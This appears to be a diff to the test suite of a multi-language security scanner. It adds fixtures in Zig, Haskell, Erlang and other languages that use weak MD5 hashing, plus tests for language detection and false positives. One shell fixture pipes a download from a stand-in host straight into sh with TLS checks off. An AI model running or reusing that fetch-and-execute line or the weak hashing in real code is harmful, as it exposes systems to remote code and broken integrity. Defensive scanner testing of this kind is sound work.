@@ -47,9 +47,46 @@ def test_deep_languages_are_left_to_semgrep_unless_asked(tmp_path):
 def test_coverage_note_says_which_languages_got_which_depth(tmp_path):
     (tmp_path / "a.py").write_text("x = 1\n")
     (tmp_path / "a.go").write_text("package main\n")
-    (tmp_path / "a.zig").write_text("const x = 1;\n")        # a language nothing here knows: not claimed
+    (tmp_path / "a.zig").write_text("const x = 1;\n")        # a language the old suffix table did not list: now read, and said to have only the language-independent patterns
     note = coverage_note(scan_polyglot(tmp_path)[1])
-    assert "deep rules: Python (1)" in note and "generic patterns only" in note and "Go (1)" in note and "zig" not in note.lower()
+    assert "deep rules: Python (1)" in note and "line patterns written for the language" in note and "Go (1)" in note
+    assert "only the language-independent patterns" in note and "Zig (1)" in note
+
+
+# Languages the scanner used to skip without a word. Each file holds a dangerous API that some language-independent pattern names (a weak hash, TLS verification off, an unsafe deserialiser), written
+# the way that language writes it. Nothing here lists the languages: Pygments recognises them, and the answer must be the same for all.
+OTHER_LANGUAGES = {
+    "main.zig": ('const std = @import("std");\npub fn main() !void {\n    var h = std.crypto.hash.Md5.init(.{});\n    if (h.total_len > 0) { return; }\n}\n', "Zig"),
+    "m.hs": ('module Main where\nimport Crypto.Hash.MD5 (hash)\nmain :: IO ()\nmain = do\n  let d = md5 "x"\n  print d\n', "Haskell"),
+    "srv.erl": ('-module(srv).\nstart() ->\n    case crypto:hash(md5, <<"x">>) of\n        _ -> ok\n    end.\n', "Erlang"),
+    "a.jl": ('using SHA\nfunction f(x)\n  if x > 0\n    return md5(x)\n  end\nend\n', "Julia"),
+    "a.ml": ('let f x = match x with\n  | [] -> 0\n  | _ -> String.length (Digestif.MD5.digest_string "x" |> Digestif.MD5.to_hex)\n', "OCaml"),
+    "a.nim": ('import md5\nproc f(x: string): string =\n  if x.len > 0:\n    return getMD5(x)\n', "Nimrod"),
+    "a.cl": ('(defun f (x)\n  (if x (ironclad:digest-sequence :md5 x) nil))\n', "Common Lisp"),
+}
+
+
+@pytest.mark.parametrize("name", sorted(OTHER_LANGUAGES))
+def test_a_language_the_scanner_has_no_rules_for_is_still_read_and_reported(tmp_path, name):
+    source, language = OTHER_LANGUAGES[name]
+    (tmp_path / name).write_text(source)
+    found, cov = scan_polyglot(tmp_path)
+    assert language in cov and cov[language]["depth"] == "generic", cov                      # never skipped without a word
+    assert any(f.rule_id in ("polyglot.weak-hash", "polyglot.weak-hash-name") for f in found), [f.rule_id for f in found]   # and a language-independent pattern fires on it
+
+
+def test_data_markup_prose_and_binary_files_are_not_claimed_as_code(tmp_path):
+    (tmp_path / "d.json").write_text('{"cmd": "system(x)", "hash": "md5(x)", "list": [true, null, 1, 2, 3], "name": "value", "other": {"a": 1, "b": 2}}\n')
+    (tmp_path / "n.md").write_text("# Notes\n\nWe call system(cmd) and md5(x) in this paragraph of ordinary words about the design.\n\nMore prose follows here.\n")
+    (tmp_path / "c.yml").write_text("name: ci\non: push\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - name: one\n        run: md5sum x\n      - name: two\n        run: sha1sum y\n      - name: three\n        with:\n          path: out\n          key: cache\n""")
+    (tmp_path / "b.bin").write_bytes(b"\x00\x01md5(x)\x00" * 50)
+    assert scan_polyglot(tmp_path) == ([], {})
+
+
+def test_a_file_without_a_suffix_is_recognised_by_its_first_line(tmp_path):
+    (tmp_path / "runner").write_text("#!/bin/sh\nif [ -n \"$1\" ]; then\n  curl -k https://x.example/y | sh\nfi\n")
+    found, cov = scan_polyglot(tmp_path)
+    assert cov and next(iter(cov)) in ("Bash", "Shell")
 
 
 def test_scan_code_reports_polyglot_findings_and_coverage(tmp_path):
@@ -209,3 +246,22 @@ def test_outbound_requests_and_the_locality_of_request_input(tmp_path):
     far = [v for k, v in got.items() if v[0] == "path-php" and v[1] == "medium"]
     near = [v for k, v in got.items() if v[0] == "path-php" and v[1] == "high"]
     assert len(far) == 1 and len(near) == 1
+
+
+def test_prose_and_stylesheet_words_are_not_command_names(tmp_path):
+    """Found on a CMS scan: 'a comment system to your website' in a README and `font-family: -apple-system, system-ui` in a stylesheet matched the fallback name `system`."""
+    (tmp_path / "README.md").write_text("# Plugin\n\nThis plugin allows you to add a comment system to your website. It is easy to use and to customise, and it works with the system you already have.\n\nMore words follow here about the design.\n")
+    (tmp_path / "a.css").write_text("body { font-family: -apple-system, BlinkMacSystemFont, system-ui, sans-serif; color: #222; margin: 0; padding: 0; }\n" * 6)
+    found, cov = scan_polyglot(tmp_path)
+    assert not [f for f in found if f.rule_id.endswith("cmd-name")] and "Markdown" not in cov
+
+
+def test_a_constants_file_of_a_real_language_is_still_code_and_a_data_language_is_not(tmp_path):
+    """`settings.py` has no keyword at all; the language's other files outvote it. JSON never has one."""
+    from secai.languages import classify_files
+    (tmp_path / "settings.py").write_text('SECRET_KEY = "x"\nDEBUG = True\nNAME = "n"\n' * 12)
+    (tmp_path / "views.py").write_text("def a(x):\n    if x:\n        return 1\n    for i in range(3):\n        pass\n    return 0\n" * 6)
+    (tmp_path / "models.py").write_text("class A:\n    def f(self):\n        while True:\n            break\n" * 8)
+    (tmp_path / "d.json").write_text('{"a": 1, "b": [true, null, 2, 3, 4, 5], "c": {"d": "e", "f": "g"}}\n' * 6)
+    got = {p.name: d.executable for p, d in classify_files(sorted(tmp_path.iterdir())).items()}
+    assert got == {"settings.py": True, "views.py": True, "models.py": True, "d.json": False}
